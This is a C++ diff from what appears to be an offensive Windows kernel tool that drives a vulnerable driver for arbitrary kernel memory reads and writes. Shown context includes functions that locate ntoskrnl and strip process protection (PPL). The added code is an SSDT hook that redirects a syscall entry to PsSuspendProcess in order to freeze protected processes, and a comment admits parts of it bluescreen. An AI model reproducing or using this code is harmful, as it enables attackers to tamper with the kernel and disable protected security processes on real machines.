@@ -132,6 +132,9 @@ UINT64 getntoskrnlbase(VulnerableDriver& driver, const kerneloffsets& offsets) {
     }
 }
 
+
+
+
 void removeppl(VulnerableDriver& driver, UINT64 pid, const kerneloffsets& offsets) {
     UINT64 target = getprocessbypid(driver, pid, offsets);
     
@@ -148,6 +151,11 @@ void removeppl(VulnerableDriver& driver, UINT64 pid, const kerneloffsets& offset
     printf("done\n");
 
 }
+
+
+
+//everything below this line bluescreens right now or is nonfunctional. 
+//the freezers dont work :( ssdt hijack bluescreens, trying to implement an 
 
 void freezer(VulnerableDriver& driver, UINT64 pid, bool freeze, const kerneloffsets& offsets) {
     UINT64 target = getprocessbypid(driver, pid, offsets);
@@ -178,6 +186,42 @@ void freezer(VulnerableDriver& driver, UINT64 pid, bool freeze, const kerneloffs
             
      driver.Read(&currentflink, currentflink, 0x8); //flink of thread 
     }
-    
+}
 
+void ssdt(VulnerableDriver& driver, UINT64 pid, bool freeze, const kerneloffsets& offsets) {
+    UINT64 ntobase = getntoskrnlbase(driver, offsets);
+    UINT64 kesdt = ntobase + offsets.KeServiceDescriptorTable;
+    UINT64 kesdtbase = 0;
+
+    //  Get the SSDT Array Base (8-byte read is fine here)
+    driver.Read(&kesdtbase, kesdt, 0x8);
+    printf("[+] ssdt struct: %016llx, services: %016llx\n", kesdt, kesdtbase);
+
+    UINT64 target = ntobase + offsets.PsSuspendProcess;
+    INT64 delta = (INT64)(target - kesdtbase);
+
+    UINT32 sysno = offsets.Syscall_NtSetQuotaInformationFile;
+    UINT64 entry_address = kesdtbase + (sysno * 4);
+
+    UINT64 block = 0;
+    driver.Read(&block, entry_address, 0x8);
+
+    // original entry
+    UINT32 orig_entry = (UINT32)(block & 0xFFFFFFFF);
+
+    // shift delta left
+    UINT32 new_entry = ((UINT32)delta << 4) | (orig_entry & 0xF);
+
+    printf("[*] Original Entry: 0x%08X\n", orig_entry);
+    printf("[*] Hooked Entry:   0x%08X\n", new_entry);
+
+    // and and or it
+    UINT64 write_block = (block & 0xFFFFFFFF00000000) | new_entry;
+
+    // write back
+    driver.Write(entry_address, write_block);
+
+// trigger syscall here, ez. 
+
+    driver.Write(entry_address, block);
 }
